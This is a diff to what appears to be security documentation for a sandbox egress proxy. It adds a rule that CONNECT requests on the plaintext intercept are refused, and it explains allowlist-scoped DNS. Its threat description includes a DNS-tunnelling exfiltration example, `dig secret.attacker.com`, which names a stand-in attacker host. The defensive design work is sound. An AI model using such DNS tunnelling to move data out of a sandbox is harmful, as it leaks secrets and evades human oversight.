@@ -82,7 +82,8 @@ The guarantees below hold only while these do:
   terminated (and ledgered: the receipt + `sluice egress` count denied raw-IP requests, so a probe
   is visible, not just dropped); an intercepted plaintext-HTTP request is allowed by `Host`, which squid verifies against
   the IP the client actually connected to (`host_verify_strict`), so a forged `Host: <allowlisted>` to
-  an arbitrary IP is refused; IPv6 is disabled entirely (we proxy v4 only, so a dual-stack app can't
+  an arbitrary IP is refused, and a client-sent `CONNECT` on that plaintext intercept is refused (squid
+  honors `CONNECT` only on the TLS intercept, and the boot self-test asserts it); IPv6 is disabled entirely (we proxy v4 only, so a dual-stack app can't
   slip out over v6). **DNS resolution is scoped to the egress allowlist**: dnsmasq forwards only allowlisted names,
   and the firewall lets only it (not app code) reach a resolver - so an agent can't tunnel exfil as
   DNS labels to an off-allowlist authoritative nameserver (`dig secret.attacker.com`): a non-allowlisted
